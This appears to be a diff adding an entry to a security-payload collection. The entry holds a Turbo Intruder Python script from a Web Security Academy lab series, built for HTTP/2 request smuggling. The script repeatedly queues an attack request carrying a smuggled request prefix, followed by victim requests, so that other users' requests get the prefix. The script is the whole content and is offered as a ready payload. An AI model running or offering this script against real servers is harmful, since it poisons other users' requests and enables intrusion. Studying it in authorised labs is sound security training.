@@ -1,0 +1,54 @@
+id: wsa/http-request-smuggling/h2_te.py
+title: h2_te.py
+category: Payloads
+tool: null
+vuln_class: Http Request Smuggling
+tags:
+- wsa
+- http-request-smuggling
+- python
+source_repo: Web-Security-Academy-Series
+source_path: http-request-smuggling/h2_te.py
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/http-request-smuggling/h2_te.py
+source_license: GPL-3.0-or-later
+upstream_hash: e810ba1ab16c7999ac61733821c84072b77b9a86ff06e1a9ccca504588ee4648
+ingest_hash: 64d0030ed2b1664c907252146f11f47e875d557d485275f896d4f330be5cc65f
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # h2_te.py
+
+  ```python
+  def queueRequests(target, wordlists):
+      engine = RequestEngine(endpoint=target.endpoint,
+                             concurrentConnections=5,
+                             engine=Engine.BURP2,
+                             maxRetriesPerRequest=0
+                             )
+      engine.start()
+
+      # This will prefix the victim's request. Edit it to achieve the desired effect.
+      prefix = '''GET /robots.txt HTTP/1.1
+  X-Ignore: X'''
+
+      # HTTP uses \r\n for line-endings. Linux uses \n so we need to normalise
+      if '\r' not in prefix:
+          prefix = prefix.replace('\n', '\r\n')
+
+      # The request engine will auto-fix the content-length for us
+      attack = target.req + prefix
+      victim = target.req
+
+      while True:
+
+          engine.queue(attack)
+          for i in range(4):
+              engine.queue(victim)
+              time.sleep(0.05)
+          time.sleep(1)
+
+
+  def handleResponse(req, interesting):
+      table.add(req)
+  ```
